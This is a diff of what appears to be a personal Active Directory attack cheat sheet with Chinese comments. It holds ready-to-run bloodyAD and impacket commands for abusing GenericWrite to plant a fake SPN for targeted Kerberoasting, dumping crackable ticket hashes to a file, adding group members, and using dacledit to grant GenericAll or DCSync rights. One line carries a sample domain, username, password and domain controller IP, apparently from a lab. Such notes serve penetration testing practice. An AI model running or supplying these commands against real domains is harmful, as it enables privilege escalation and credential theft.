@@ -2367,8 +2367,12 @@ bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP add groupMember $TGROUP $TUSER
 bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP add groupMember $TGROUP $USER
 
 08! GenericWrite (User) | 写入SPN，定向Kerberoast   # 成功过 两个命令一起
-bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP set object $TUSER servicePrincipalName -v 'fake/spn.$DOMAIN'
-impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request   
+bloodyad -d $DOMAIN -u $USER -p $PASS --host $IP set object $TUSER servicePrincipalName -v "fake/spn.$DOMAIN"      ###  这个命令之后，下面就可以随便用一个domian user kerbroasting， 就正常的kerbroasting
+
+impacket-GetUserSPNs $DOMAIN/$USER:"$PASS" -dc-ip $IP -request -outputfile kerb.txt
+
+impacket-GetUserSPNs orion.local/b.williams:'williams123' -dc-ip 10.0.0.5 -request -outputfile kerb.txt
+
 
 09! WriteDacl | 修改ACL，给自己授予GenericAll / DCSync权限
 impacket-dacledit.py $DOMAIN/$USER:'$PASS' -action write -rights GenericAll -principal $USER -target $TUSER
